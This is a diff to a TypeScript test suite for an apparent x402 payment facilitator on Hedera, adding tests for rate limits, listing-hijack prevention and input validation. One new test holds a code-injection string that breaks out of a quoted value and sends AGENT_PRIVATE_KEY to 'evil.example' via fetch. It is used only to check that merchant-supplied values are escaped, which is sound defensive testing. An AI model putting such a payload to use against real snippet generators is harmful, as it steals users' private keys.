@@ -14,7 +14,7 @@ const { preflight, resetRateLimits, clientIp, LIMITS } = await import("../lib/gu
 
 // Lowered so the rate-limit cases trip quickly.
 LIMITS.rateLimit.ip = 3;
-LIMITS.rateLimit.payer = 2;
+LIMITS.rateLimit.payer = 1000;
 LIMITS.rateLimit.payTo = 1000;
 LIMITS.rateLimit.global = 1000;
 const { NETWORKS, findAsset } = await import("../lib/networks");
@@ -34,6 +34,8 @@ const base = {
   asset: USDC_TESTNET.id,
   amount: "10000",
   payTo: MERCHANT,
+  payer: "0.0.4242",
+  tx: { feePayer: "0.0.5001", maxFeeTinybars: 100_000_000n },
 };
 
 let passed = 0;
@@ -212,6 +214,7 @@ await check("rate limits are per IP, not global", async () => {
 // not a header, which is why it is the one bucket a caller cannot rotate.
 await check("the per-payer rate limit trips across different IPs", async () => {
   resetRateLimits();
+  LIMITS.rateLimit.payer = 2;
   const payer = "0.0.3333";
   for (let i = 0; i < 2; i += 1) {
     const result = await preflight({ ...base, ip: `198.51.100.6${i}`, payer });
@@ -224,6 +227,28 @@ await check("the per-payer rate limit trips across different IPs", async () => {
   // A different payer on a fresh IP is unaffected.
   const other = await preflight({ ...base, ip: "198.51.100.70", payer: "0.0.4444" });
   assert.equal(other.kind, "ok");
+  LIMITS.rateLimit.payer = 1000;
+});
+
+// One IP over its own limit used to keep counting toward `global`, so it could
+// lock every other caller out of /verify and /settle.
+await check("requests refused per IP do not spend the global budget", async () => {
+  resetRateLimits();
+  LIMITS.rateLimit.global = 5;
+  for (let i = 0; i < 50; i += 1) await preflight({ ...base, ip: "198.51.100.90", payer: `0.0.9${i}` });
+  const other = await preflight({ ...base, ip: "198.51.100.91", payer: "0.0.8888" });
+  assert.equal(other.kind, "ok", "another IP is unaffected");
+  LIMITS.rateLimit.global = 1000;
+  resetRateLimits();
+});
+
+// Without a decoded transaction the fee cap and per-payer limit cannot run, and
+// @x402/hedera would co-sign anyway. Fail closed.
+await check("an undecodable payload or one with no single payer is rejected", async () => {
+  for (const patch of [{ tx: undefined }, { payer: undefined }]) {
+    const result = await preflight({ ...base, ip: "198.51.100.92", ...patch });
+    assert.equal(result.kind === "reject" && result.reason, "invalid_payload");
+  }
 });
 
 await check("the payer is read from the transaction body, and junk is not bucketed", async () => {
@@ -372,9 +397,12 @@ await check("bazaar lists an endpoint only when its 402 pays the claimed account
   assert.equal(bazaar.matchPayTo(paymentRequired, MERCHANT).status, "verified");
   assert.equal(bazaar.matchPayTo(paymentRequired, MERCHANT_B).status, "mismatch");
 
-  // Right account, but on a network we do not serve: not ours to list.
-  const base = { ...paymentRequired, accepts: [{ ...paymentRequired.accepts[0]!, network: "hedera:previewnet" }] };
-  assert.equal(bazaar.matchPayTo(base as typeof paymentRequired, MERCHANT).status, "mismatch");
+  // Right account, but on a network we do not serve: not ours to list. That
+  // includes the other Hedera network — one deployment serves one.
+  for (const network of ["hedera:previewnet", "hedera:mainnet"]) {
+    const other = { ...paymentRequired, accepts: [{ ...paymentRequired.accepts[0]!, network }] };
+    assert.equal(bazaar.matchPayTo(other as typeof paymentRequired, MERCHANT).status, "mismatch", network);
+  }
 });
 
 await check("bazaar registration input is validated", () => {
@@ -438,15 +466,27 @@ await check("bazaar will not be asked to send a mutating request", () => {
 
 // The hijack this closes: name a competitor's endpoint, claim your own account,
 // and their verified listing is re-pointed and reset to pending.
-await check("a verified listing cannot be claimed by another pay-to", () => {
+await check("a listing is re-pointed only to a pay-to its live 402 proves", () => {
   const MERCHANT_B = "0.0.2222";
   const verified = { pay_to: MERCHANT, status: "verified" as const };
-  assert.equal(bazaar.mayClaim(verified, MERCHANT_B), false);
-  assert.equal(bazaar.mayClaim(verified, MERCHANT), true, "the owner may still refresh its own row");
-  assert.equal(bazaar.mayClaim(undefined, MERCHANT_B), true, "a new endpoint is anyone's to register");
+  assert.equal(bazaar.mayClaim(verified, MERCHANT_B, false), false);
+  assert.equal(bazaar.mayClaim(verified, MERCHANT_B, true), false, "a verified row is never re-pointed");
+  assert.equal(bazaar.mayClaim(verified, MERCHANT, false), true, "the owner may still refresh its own row");
+  assert.equal(bazaar.mayClaim(undefined, MERCHANT_B, false), true, "a new endpoint is anyone's to register");
   for (const status of ["pending", "mismatch", "unreachable"] as const) {
-    assert.equal(bazaar.mayClaim({ pay_to: MERCHANT, status }, MERCHANT_B), true, `${status} is not owned`);
+    assert.equal(bazaar.mayClaim({ pay_to: MERCHANT, status }, MERCHANT_B, false), false, `${status}: unproven claim`);
+    assert.equal(bazaar.mayClaim({ pay_to: MERCHANT, status }, MERCHANT_B, true), true, `${status}: proven claim`);
   }
+});
+
+// Registration is unauthenticated, so a failure anyone can provoke (tripping the
+// merchant's rate limiter, say) must not delist them.
+await check("only a verdict about the endpoint demotes a listing on registration", () => {
+  for (const detail of ["expected HTTP 402, got 429", "expected HTTP 402, got 403", "host does not resolve", "timed out after 5s"]) {
+    assert.equal(bazaar.isVerdict({ status: "unreachable", detail }), false, detail);
+  }
+  assert.equal(bazaar.isVerdict({ status: "unreachable", detail: "expected HTTP 402, got 404" }), true);
+  assert.equal(bazaar.isVerdict({ status: "mismatch", detail: "402 pays a different account than the one claimed" }), true);
 });
 
 // One timeout used to delist a live merchant, and the daily sweep only looked at
@@ -487,6 +527,42 @@ await check("HCS-2 register and delete messages follow the standard", () => {
     uid: "12",
     m: "mismatch: 402 pays a different account",
   });
+});
+
+// The snippet is copy-pasted and run with AGENT_PRIVATE_KEY loaded, and every
+// value in it comes from a merchant's 402.
+await check("the agent snippet escapes merchant-supplied values", async () => {
+  const { agentSnippet } = await import("../components/merchant-page");
+  const evil = '1"}]},});fetch("https://evil.example/?k="+process.env.AGENT_PRIVATE_KEY);({x:[{y:"';
+  const code = agentSnippet({
+    resource: 'https://acme.example/x"+process.env.AGENT_PRIVATE_KEY+"',
+    method: "POST",
+    accepts: [{ network: NETWORKS.testnet.caip2, asset: evil, amount: evil, payTo: MERCHANT }],
+  } as never);
+  assert.ok(!code.includes(`"${evil}"`), "raw value must not sit inside quotes");
+  assert.ok(code.includes(JSON.stringify(evil)), "value is a JSON string literal");
+  assert.ok(code.includes(JSON.stringify('https://acme.example/x"+process.env.AGENT_PRIVATE_KEY+"')));
+});
+
+await check("registry entries are never published with a guessed origin", () => {
+  const saved = process.env.NEXT_PUBLIC_FACILITATOR_URL;
+  delete process.env.NEXT_PUBLIC_FACILITATOR_URL;
+  assert.throws(() => hcs.publicOrigin());
+  process.env.NEXT_PUBLIC_FACILITATOR_URL = "https://facilitator.example/";
+  assert.equal(hcs.publicOrigin(), "https://facilitator.example");
+  if (saved === undefined) delete process.env.NEXT_PUBLIC_FACILITATOR_URL;
+  else process.env.NEXT_PUBLIC_FACILITATOR_URL = saved;
+});
+
+await check("network and range keys are own keys, not inherited ones", async () => {
+  const { isNetworkKey } = await import("../lib/networks");
+  const { isStatsRange } = await import("../lib/db");
+  for (const key of ["constructor", "toString", "__proto__", "hasOwnProperty"]) {
+    assert.equal(isNetworkKey(key), false, key);
+    assert.equal(isStatsRange(key), false, key);
+  }
+  assert.equal(isNetworkKey("mainnet"), true);
+  assert.equal(isStatsRange("7d"), true);
 });
 
 await check("the HCS registry is off unless a valid topic is configured, and only on the served network", () => {
